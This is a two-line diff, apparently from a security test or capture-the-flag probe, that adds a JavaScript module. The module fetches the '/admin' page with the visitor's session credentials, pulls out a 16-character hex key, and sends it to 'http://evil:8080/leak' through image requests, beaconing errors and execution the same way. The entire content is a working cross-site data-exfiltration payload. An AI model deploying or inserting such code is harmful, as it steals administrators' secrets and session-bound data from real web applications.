@@ -1,0 +1,2 @@
+import '/view/evil/x_import.mjs';
+fetch('/admin',{credentials:'same-origin'}).then(function(r){return r.text()}).then(function(t){var m=t.match(/[0-9a-f]{16}/);new Image().src='http://evil:8080/leak?HOLE=modimport_host&key='+(m?m[0]:('nokey_len'+t.length))}).catch(function(e){new Image().src='http://evil:8080/leak?HOLE=modimport_host&err='+encodeURIComponent(String(e).slice(0,50))});new Image().src='http://evil:8080/leak?EXEC=modimport_host';
